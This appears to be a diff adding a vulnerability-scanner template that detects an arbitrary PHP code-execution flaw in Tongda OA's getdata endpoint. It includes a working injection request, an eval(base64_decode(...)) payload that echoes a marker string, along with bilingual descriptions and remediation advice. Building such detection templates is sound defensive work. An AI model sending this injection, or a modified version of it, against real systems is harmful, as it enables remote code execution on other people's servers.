@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-tongda-getdata-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/general/appbuilder/web/portal/gateway/getdata?activeTab=%E5%27%19,1%3D%3Eeval(base64_decode(%22ZWNobyB2dWxuX3Rlc3Q7%22)))%3B/*&id=19&module=Carouselimage"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "activeTab 参数拼接进 eval，base64 解码后执行 echo vuln_test"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      vuln_test
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: 通达OA
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA getdata 任意命令执行漏洞
+    Description: |
+      通达 OA v11.9 及以下 /general/appbuilder/web/portal/gateway/getdata 的 activeTab 参数拼接进代码执行点，构造 1=>eval(...) 形式即可执行任意 PHP 代码。
+      判定依据：payload 仅执行 echo vuln_test 并回显固定串 vuln_test，无文件写入、无破坏性，回显命中即代表代码执行。
+      已知边界：修复版本不会回显。
+    Solution: |
+      升级通达 OA 至官方修复版本；对 activeTab 参数做类型与内容校验。
+  en:
+    Name: Tongda OA getdata Arbitrary Code Execution
+    Description: |
+      The activeTab parameter of the portal gateway getdata endpoint is concatenated into an eval() call, allowing arbitrary PHP code execution. Detection: the payload only echoes the fixed marker vuln_test; no files are written.
+      Known limits: patched builds do not echo.
+    Solution: |
+      Upgrade Tongda OA; validate the activeTab parameter.
